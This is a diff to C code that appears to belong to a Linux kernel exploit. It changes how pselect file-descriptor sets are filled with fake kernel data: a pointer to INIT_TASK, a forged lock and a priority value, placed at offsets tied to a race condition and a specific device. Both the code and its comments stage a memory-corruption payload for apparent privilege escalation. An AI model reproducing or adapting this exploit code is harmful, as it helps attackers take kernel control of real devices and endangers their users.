@@ -75,14 +75,20 @@ void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   FD_ZERO(out);
   FD_ZERO(ex);
 
+  // MUNCH res-race (pselect6 word 15): waiter task/lock/prio land in
+  // res_out[1/2/3] (not out[2/3/4] as on T878U word 16). in/out/ex 0-14 are the
+  // input sets (zeroed by prepare); res_out is painted by selecting an
+  // all-OUT-ready timerfd. The pselect path still uses pselect() with NFDS=320;
+  // the kernel copies res_out into the caller's out set via copy_to_user().
+  // For the aresin-style direct-paint fallback we place the payload in out[1-3].
   fdset_put_word(in, 0, fake_w0);
   fdset_put_word(in, 1, 0);
   fdset_put_word(in, 2, 0);
   fdset_put_word(in, 3, 0);
-  fdset_put_word(ex, 0, text_addr(INIT_TASK));
-  fdset_put_word(ex, 1, fake_lock);
-  fdset_put_word(ex, 2, 3);
-  fdset_put_word(ex, 3, 0);
+  fdset_put_word(out, 1, text_addr(INIT_TASK)); // res_out[1] = word 21
+  fdset_put_word(out, 2, fake_lock);            // res_out[2] = word 22
+  fdset_put_word(out, 3, 3);                    // res_out[3] = word 23 (prio)
+  fdset_put_word(ex, 0, 0);
 }
 
 void do_pselect_fake_lock_route(void) {
